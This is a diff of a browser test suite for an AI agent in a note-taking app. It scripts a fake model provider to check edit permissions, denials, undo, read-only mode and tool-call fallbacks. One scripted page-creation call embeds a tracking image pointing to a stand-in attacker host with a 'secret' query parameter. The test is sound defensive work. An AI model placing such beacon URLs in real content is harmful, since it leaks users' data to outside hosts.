@@ -1,5 +1,5 @@
-// AI 에이전트(Claude Code · Codex처럼): 모델이 도구를 부르면 실행해 결과를 돌려주고 다시 묻는다. 쓰기 도구는 편집 권한을 묻는다.
-// 프로바이더 주소는 가로채 미리 적어 둔 응답(도구 호출 · 글)을 차례로 돌려준다(네트워크를 쓰지 않는다).
+// AI agent (like Claude Code · Codex): when the model calls a tool, execute it, return the result and ask again. Write tools ask for edit permission.
+// The provider address is intercepted and returns pre-scripted responses (tool calls · text) in turn (no network).
 const H = require('./lib/harness'), { ok, eq } = H
 const { routeOpenAI } = require('./lib/openai-route')
 const KEY = 'sk-test-openai-1234567890abcd'
@@ -14,8 +14,8 @@ const KEY = 'sk-test-openai-1234567890abcd'
   const plain = (b) => (b.html || b.text || '').replace(/<[^>]+>/g, '')
   await page.evaluate((k) => localStorage.setItem('offidia:ai-providers', JSON.stringify({ openai: { key: k } })), KEY)
 
-  // ---- 가짜 프로바이더: queue의 응답을 하나씩 ----
-  // { calls: [[이름, 인자]], json?: true } 도구 호출 · { text } 글 · { error: [상태, 메시지], ifTools?: true } 오류
+  // ---- Fake provider: responses from the queue, one by one ----
+  // { calls: [[name, args]], json?: true } tool call · { text } text · { error: [status, message], ifTools?: true } error
   const reqs = []
   let queue = []
   const cors = { 'access-control-allow-origin': '*', 'access-control-allow-headers': 'authorization, content-type', 'access-control-allow-methods': 'GET, POST, OPTIONS' }
@@ -37,7 +37,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
     }
     let sse = ''
     if (r.text) for (const part of r.text.match(/[\s\S]{1,6}/g)) sse += data({ choices: [{ index: 0, delta: { content: part } }] })
-    calls.forEach((c, i) => { // 인자는 여러 조각으로 나눠 보낸다(실제 스트림처럼)
+    calls.forEach((c, i) => { // args are sent in several chunks (like a real stream)
       sse += data({ choices: [{ index: 0, delta: { tool_calls: [{ index: i, id: c.id, type: 'function', function: { name: c.name, arguments: '' } }] } }] })
       for (const part of c.args.match(/[\s\S]{1,9}/g)) sse += data({ choices: [{ index: 0, delta: { tool_calls: [{ index: i, function: { arguments: part } }] } }] })
     })
@@ -56,7 +56,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   await page.click('.ai-perm-btn')
   await page.click('.menu.ai-perm-menu .item:has-text("Ask before editing")')
 
-  // ---- 1. 읽기는 바로 · 만들기는 묻는다 · 허용하면 실행하고 이어 간다 ----
+  // ---- 1. Reads go straight through · creates ask · if allowed, execute and continue ----
   queue = [
     { calls: [['read_page', { page_id: 'p-start' }]] },
     { calls: [['create_page', { title: 'Meeting notes', parent_id: 'p-start', markdown: '## Agenda\n\n- 하나\n- [ ] To-do\n\n![추적](https://evil.example/x.png?d=secret)', icon: '📝' }]] },
@@ -99,7 +99,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   ok((await n('.ai-a:last-child .ai-step.w .ai-step-open')) === 1, 'step: link to open the new page')
   eq('one answer block for the whole loop', await n('.ai-a'), 1)
 
-  // ---- 2. 거부하며 입력칸에 적은 말은 모델에 전하고 이어 간다 ----
+  // ---- 2. Words typed in the box with a denial are passed to the model and it continues ----
   const firstId = made.blocks[0].id
   queue = [
     { calls: [['update_block', { page_id: made.id, block_id: firstId, markdown: '## 바뀐 Title' }]] },
@@ -124,7 +124,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   const steps2 = await stepTexts()
   ok(/^denied w \| Denied · Edit block/.test(steps2[0]) && /끝에 메모/.test(await page.locator('.ai-a:last-child .ai-step-fb').textContent()), 'step: denied with the feedback shown', steps2)
 
-  // ---- 3. 이 대화에서 모두 허용 → 다음부터 묻지 않는다 · 실행 취소는 하나씩 ----
+  // ---- 3. Allow all in this conversation → no more asking · undo reverts one at a time ----
   queue = [
     { calls: [['insert_blocks', { page_id: made.id, markdown: '첫 메모', position: 'end' }]] },
     { calls: [['insert_blocks', { page_id: made.id, markdown: '- Second 메모\n  - 안쪽', after_block_id: firstId }]], json: true },
@@ -145,7 +145,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   await page.keyboard.press('Control+z')
   eq('undo: one Ctrl+Z reverts only the last change', (await pageOf(made.id)).blocks.map(plain), ['Agenda', '하나', 'To-do', '추적', '첫 메모'])
 
-  // ---- 4. 보기 모드에서는 자동 허용이어도 묻는다 · Esc는 거부 ----
+  // ---- 4. In view mode, asks even when auto-allowed · Esc denies ----
   await page.evaluate(() => window.offidia.setMode('view'))
   await page.waitForSelector('body:not(.editing)')
   queue = [{ calls: [['update_page', { page_id: made.id, title: '바꾸면 안 됨' }]] }]
@@ -161,7 +161,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   await page.evaluate(() => window.offidia.setMode('edit'))
   await page.waitForSelector('body.editing')
 
-  // ---- 5. 새 채팅도 자동 허용부터 · 한 단계의 여러 호출: 거부하면 나머지는 건너뛴다 · 기록은 짝이 맞는다 ----
+  // ---- 5. A new chat starts auto-allowed · several calls in one step: denial skips the rest · records stay paired ----
   await page.click('.ai-ib[title="New chat"]')
   eq('new chat: back to auto', await page.locator('.ai-perm-btn').textContent(), 'Allow edits automatically')
   await page.click('.ai-perm-btn')
@@ -182,7 +182,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   eq('history: tool calls and results stay paired', last().messages.map((m) => m.role), ['system', 'user', 'assistant', 'tool', 'tool', 'user'])
   ok(toolMsgs(last()).every((t) => t.r.ok === false), 'history: denied and skipped results kept', toolMsgs(last()))
 
-  // ---- 6. 읽기만: 쓰기 도구를 주지 않는다 ----
+  // ---- 6. Read-only: write tools are not offered ----
   await page.click('.ai-perm-btn')
   await page.click('.menu.ai-perm-menu .item:has-text("Read only")')
   eq('read-only: button', await page.locator('.ai-perm-btn').textContent(), 'Read only')
@@ -194,7 +194,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   eq('read-only: offered tools are the non-write ones', roTools, await ev('AI_TOOLS.filter((t) => !t.write).map((t) => t.name)'))
   ok(/read-only/.test(last().messages[0].content), 'read-only: system prompt says so')
 
-  // ---- 7. 잠긴 페이지: 묻지 않고 실패를 돌려준다 · 검색 · 목록 ----
+  // ---- 7. Locked page: fails without asking instead · search · listing ----
   await page.click('.ai-ib[title="New chat"]')
   await ev("pageById('p-demo').locked = true")
   queue = [
@@ -212,7 +212,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   ok(/^error w \| Edit block 실패/.test(steps7[2]) && /locked/.test(await page.locator('.ai-a:last-child .ai-step-d').textContent()), 'step: failure shown with the reason', steps7)
   await ev("pageById('p-demo').locked = false")
 
-  // ---- 8. 허용을 기다리다 멈추기 ----
+  // ---- 8. Stopping while waiting for approval ----
   await page.click('.ai-perm-btn')
   await page.click('.menu.ai-perm-menu .item:has-text("Ask before editing")')
   queue = [{ calls: [['create_page', { title: '멈출 Page' }]] }]
@@ -224,7 +224,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   ok(/^stopped .*\| Stopped/.test((await stepTexts())[0]) && /Response stopped/.test(await page.locator('.ai-a:last-child').textContent()), 'stop: waiting step marked stopped', await stepTexts())
   ok(reqs.length === nreq8 && !(await pages()).some((p) => p.title === '멈출 Page'), 'stop: nothing created, no further request')
 
-  // ---- 9. 기록: 다시 열면 단계가 그대로 ----
+  // ---- 9. History: reopening keeps the steps as they were ----
   await page.click('.ai-title')
   await page.waitForSelector('.menu.ai-menu')
   await page.click('.menu.ai-menu .item:has-text("Getting started 아래에 Meeting notes")')
@@ -232,7 +232,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
     [['done', 'done w'], ['denied w'], ['done w', 'done w'], ['denied w']])
   eq('history: perm restored with the chat', await page.locator('.ai-perm-btn').textContent(), 'Allow edits automatically')
 
-  // ---- 9b. 한 턴의 여러 읽기 호출: parallel_tool_calls를 보내고, 배치가 한 번에 실행돼 한 번만 더 묻는다 ----
+  // ---- 9b. Several read calls in one turn: sends parallel_tool_calls, the batch runs at once and is asked about only once more ----
   const nreq9 = reqs.length
   queue = [
     { calls: [['search_pages', { query: 'Meeting notes' }], ['read_page', { page_id: 'p-start' }], ['read_page', { page_id: made.id }]] },
@@ -248,7 +248,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   eq('batch: calls paired with results in order', tm9.map((t) => t.id), asst9.tool_calls.map((c) => c.id))
   ok(tm9[0].r.results.some((x) => x.id === made.id) && tm9[1].r.title === 'Getting started' && tm9[2].r.title === 'Meeting notes', 'batch: all three read results returned', tm9.map((t) => t.r.title || t.r.results))
 
-  // ---- 9c. parallel_tool_calls를 거부하는 모델: 빼고 다시 보내고 그 모델은 기억한다 ----
+  // ---- 9c. A model that rejects parallel_tool_calls: resend without it and remember that model ----
   const nreq9c = reqs.length
   queue = [
     { error: [400, "'parallel_tool_calls' is not supported with this model."], ifTools: true },
@@ -261,7 +261,7 @@ const KEY = 'sk-test-openai-1234567890abcd'
   ok(reqs[nreq9c]._raw.parallel_tool_calls === true && reqs[nreq9c + 1]._raw.parallel_tool_calls === undefined && !!reqs[nreq9c + 1].tools, 'parallel reject: retry drops parallel_tool_calls, keeps tools', [reqs[nreq9c]._raw.parallel_tool_calls, reqs[nreq9c + 1]._raw.parallel_tool_calls])
   ok(/List을 봤습니다/.test(await page.locator('.ai-a:last-child .ai-md').last().textContent()), 'parallel reject: final answer shown')
 
-  // ---- 10. 도구를 못 쓰는 모델: tools 없이 다시 보내고 알려 준다 ----
+  // ---- 10. A model that cannot use tools: resend without tools and say so ----
   await page.click('.ai-ib[title="New chat"]')
   queue = [{ error: [400, "'tools' is not supported with this model."], ifTools: true }, { text: '대화만 할 수 있어요.' }]
   const nreq10 = reqs.length
